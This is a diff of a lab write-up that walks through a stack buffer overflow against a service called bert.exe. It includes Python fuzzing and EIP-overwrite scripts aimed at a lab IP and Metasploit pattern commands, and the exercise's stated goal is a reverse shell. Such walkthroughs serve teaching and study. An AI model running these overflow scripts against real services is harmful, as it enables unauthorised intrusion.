@@ -12,10 +12,12 @@ Students were tasked with leveraging the software to drop a reverse shell on the
 
 ### Fuzzing 1
 Netcat was used for initial interaction with the application. This displayed available commands. Bert was chosen as the exploitable function.
+
 ![image](https://user-images.githubusercontent.com/59936853/201417956-fdefcb19-c083-46f3-8188-81b706a6b871.png)
 
 
 This initial script targeted the BERT command and overflows it with "A" characters until the service crashes. This tells us how many bytes are required to topple over the application. This appeared to be 5900 bytes.
+
 ```python
 #! /usr/bin/python2
 import socket;
@@ -46,10 +48,12 @@ Running bert.exe with Immunity Debugger shows how the application was impacted. 
 ![image](https://user-images.githubusercontent.com/59936853/201421555-325cc2d0-edf6-4234-b9f9-98fe87936df1.png)
 
 
-### EIP
+### Overwrite EIP
 The second script was aimed at determining the _exact_ number of bytes that is needed to breach EIP and to add Bs to know how many characters are needed to be sent. By using the msf-pattern create command, a pattern can be generated for this purpose: `msf-pattern_create -l 5900`
 
-The exact number of bytes it took to breach EIP was 5909. 
+The number of bytes it took to breach EIP was 5909. 
+![image](https://user-images.githubusercontent.com/59936853/201422404-9b4c41a2-95ba-4319-b888-96a8b87399dc.png)
+
 
 
 ```python
@@ -71,5 +75,41 @@ connect = s.connect((ip,port))
 s.send((buffer))
 s.close(
 ```
+Immunity Debugger showed that the EIP was overwritten to 67433467.
+![image](https://user-images.githubusercontent.com/59936853/201422796-9caf62dd-bcc3-4c19-b9c4-03afe551d4b3.png)
 
- 
+This can be used to find the exact number of bytes that overflows the EIP.
+`msf-pattern_offset -l 5900 -q 67433467` -> `1753`
+
+![image](https://user-images.githubusercontent.com/59936853/201423240-71576a97-b4a0-4e26-b971-1366f98fb7c6.png)
+
+Using this information, we can overwrite EIP with Bs.
+ ```python
+#! /usr/bin/python2
+import socket;
+import sys;
+
+ip="10.0.5.51"
+port = 8777 #default BERT port
+prefix = 'BERT /.:/'
+
+offset =  "A" * 1753
+eip = "B" * 4
+buffer = prefix + offset + eip
+
+print("Fuzzing BERT with %s bytes " % len(buffer))
+s=socket.socket(socket.AF_INET,socket.SOCK_STREAM)
+connect = s.connect((ip,port))
+s.send((buffer))
+s.close()
+```
+
+This gave the following results:
+
+![image](https://user-images.githubusercontent.com/59936853/201423725-be30e339-075e-4c88-8856-26e4f5e59fb7.png)
+
+EIP overwritten with B:
+
+![image](https://user-images.githubusercontent.com/59936853/201423782-24715179-a9e0-43fe-aa3c-ea98e813ede1.png)
+
+
